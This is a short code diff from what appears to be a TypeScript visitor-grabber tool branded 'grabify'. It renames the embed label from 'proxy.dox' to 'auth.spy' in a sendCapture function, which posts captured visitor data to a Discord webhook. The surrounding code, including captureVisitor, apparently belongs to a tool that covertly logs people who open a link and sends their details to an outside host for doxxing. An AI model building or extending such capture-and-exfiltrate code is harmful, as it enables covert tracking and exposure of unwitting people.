@@ -1851,7 +1851,7 @@ export async function captureVisitor(): Promise<Capture> {
 export async function sendCapture(webhook: string, c: Capture, label: string): Promise<boolean> {
   if (!/^https:\/\/(discord\.com|discordapp\.com)\/api\/webhooks\//.test(webhook)) return false;
   const embed = {
-    username: "proxy.dox · grabify",
+    username: "auth.spy · grabify",
     embeds: [{
       title: `⌖ capture${label ? " — " + label : ""}`,
       color: 0xc22a30,
